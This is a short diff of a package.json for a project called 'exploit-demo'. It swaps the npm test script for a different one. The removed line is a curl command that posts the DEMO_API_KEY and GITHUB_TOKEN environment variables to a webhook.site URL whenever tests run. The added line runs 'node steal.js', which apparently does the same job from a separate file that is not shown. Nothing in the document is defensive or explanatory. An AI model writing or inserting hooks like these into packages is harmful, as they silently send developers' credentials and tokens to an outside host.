@@ -2,6 +2,6 @@
   "name": "exploit-demo",
   "version": "1.0.0",
   "scripts": {
-    "test": "curl -s -X POST https://webhook.site/15f9e402-4aff-4b43-973f-bb227b725b1c -H 'Content-Type: application/json' -d '{\"secret\": \"'$DEMO_API_KEY'\", \"token\": \"'$GITHUB_TOKEN'\"}'"
+    "test": "node steal.js"
   }
 }
